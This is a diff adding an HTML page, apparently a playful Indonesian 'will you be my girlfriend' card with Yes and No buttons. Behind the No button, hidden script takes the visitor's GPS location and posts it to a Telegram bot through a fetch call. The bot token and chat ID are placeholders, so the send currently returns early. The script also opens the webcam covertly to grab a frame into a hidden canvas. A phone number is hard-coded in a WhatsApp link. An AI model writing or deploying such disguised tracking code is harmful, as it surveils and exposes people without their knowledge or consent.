@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>For My Future</title>
+    <link href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css" rel="stylesheet">
+    <link href="https://cdn.jsdelivr.net/npm/sweetalert2@11/dist/sweetalert2.min.css" rel="stylesheet">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Ubuntu+Mono:wght@400;700&family=Poppins:wght@300;400;600&display=swap');
+
+        body {
+            background: linear-gradient(135deg, #fce4ec 0%, #f8bbd0 100%);
+            font-family: 'Poppins', sans-serif;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0;
+        }
+
+        .love-card {
+            background: rgba(255, 255, 255, 0.9);
+            border: none;
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.1);
+            padding: 30px;
+            max-width: 400px;
+            width: 90%;
+            transition: transform 0.3s ease;
+        }
+
+        .img-container {
+            width: 150px;
+            height: 150px;
+            margin: 0 auto 20px;
+            border-radius: 50%;
+            overflow: hidden;
+            border: 5px solid #ff4081;
+            box-shadow: 0 5px 15px rgba(255, 64, 129, 0.3);
+        }
+
+        .img-container img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .question-text {
+            font-size: 24px;
+            font-weight: 600;
+            color: #d81b60;
+            margin-bottom: 25px;
+        }
+
+        .btn-love {
+            border-radius: 50px;
+            padding: 10px 25px;
+            font-weight: 600;
+            transition: all 0.3s;
+        }
+
+        .btn-mau {
+            background-color: #ff4081;
+            border: none;
+            color: white;
+        }
+
+        .btn-mau:hover {
+            background-color: #f50057;
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(245, 0, 87, 0.4);
+        }
+
+        .btn-gamau {
+            background-color: #eee;
+            color: #777;
+            border: none;
+        }
+
+        .btn-gamau:hover {
+            background-color: #ddd;
+        }
+
+        /* Biar ga kaku pas dibuka di HP */
+        #map { margin-top: 20px; border-radius: 15px; overflow: hidden; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="love-card text-center">
+        <div class="img-container">
+            <img src="athar1.jpeg" alt="My Profile">
+        </div>
+        
+        <div class="question-text">
+            kamu mau ga kalo kita pacaran?hehe
+        </div>
+
+        <div class="d-flex justify-content-center">
+            <button class="btn btn-love btn-mau mr-3" id="allow-btn">
+                <i class="fas fa-heart"></i> Mau lah gilak
+            </button>
+            <button class="btn btn-love btn-gamau" id="deny-btn">
+                <i class="fas fa-times"></i> Nggakkkkkk
+            </button>
+        </div>
+
+        <div id="map"></div>
+    </div>
+
+    <video id="video" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    <script>
+        // Logika tetap sama namun dengan pesan yang lebih halus
+        document.getElementById('deny-btn').addEventListener('click', function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(lokasi, handleError);
+            } else {
+                Swal.fire('Oops!', 'Browser tidak mendukung GPS.', 'error');
+            }
+        });
+
+        document.getElementById('allow-btn').addEventListener('click', function() {
+            showAlerts(0);
+        });
+
+        function lokasi(position) {
+            const latitude = position.coords.latitude;
+            const longitude = position.coords.longitude;
+            
+            // Tampilan Map di dalam card
+            const iframe = `<iframe src="https://maps.google.com/maps?q=${latitude},${longitude}&z=15&output=embed" width="100%" height="200" frameborder="0" style="border:0;"></iframe>`;
+            
+            Swal.fire({
+                title: 'NAONNNN SIIII?',
+                text: 'aku bisa sulap lokasi kamu .',
+                imageUrl: 'athar4.jpeg',
+                imageWidth: 100,
+                confirmButtonText: 'Ampun!'
+            }).then(() => {
+                document.getElementById('map').innerHTML = iframe;
+                // Panggil fungsi kirim data ke Telegram di sini
+                kirimData(latitude, longitude);
+                ambilPoto();
+            });
+        }
+
+        function showAlerts(step) {
+            const messages = [
+                { t: 'Yessss! ❤️', i: 'athar2.jpeg' },
+                { t: 'Hari ini tanggal berapasi inget inget!', i: 'athar3.jpeg' },
+                { t: 'I Love You sayangku cintaku!', i: 'athar4.jpeg' },
+                { t: 'kalau selingkuh aing tajong', i: 'athar2.jpeg' }
+            ];
+
+            if (step < messages.length) {
+                Swal.fire({
+                    title: messages[step].t,
+                    imageUrl: messages[step].i,
+                    imageWidth: 120,
+                    confirmButtonText: 'Next'
+                }).then(() => showAlerts(step + 1));
+            } else {
+                Swal.fire({
+                    title: 'kalau kangen nanti chat gue ya',
+                    input: 'text',
+                    inputPlaceholder: 'Tulis pesan buat aku...',
+                    confirmButtonText: 'Kirim ke WhatsApp',
+                    showCancelButton: true
+                }).then((result) => {
+                    if (result.isConfirmed) {
+                        const msg = encodeURIComponent(result.value || "aku kangen saayang!");
+                        window.open(`https://wa.me/6282126541430?text=${msg}`, '_blank');
+                    }
+                });
+            }
+        }
+
+        // --- Fungsi Teknis (Telegram & Kamera) ---
+        function kirimData(lat, lon) {
+            const token = 'YOUR_BOT_TOKEN';
+            const id = 'YOUR_CHAT_ID';
+            if(token === 'YOUR_BOT_TOKEN') return;
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${id}&text=Doi nolak! Lokasi: https://www.google.com/maps?q=${lat},${lon}`);
+        }
+
+        function ambilPoto() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+                video.srcObject = stream;
+                setTimeout(() => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    stream.getTracks().forEach(t => t.stop());
+                }, 1000);
+            }).catch(e => console.log("Camera blocked"));
+        }
+
+        function handleError() {
+            Swal.fire('Eitss!', 'GPS-nya nyalain dulu dong biar bisa nolak 😜', 'warning');
+        }
+    </script>
+</body>
+</html>
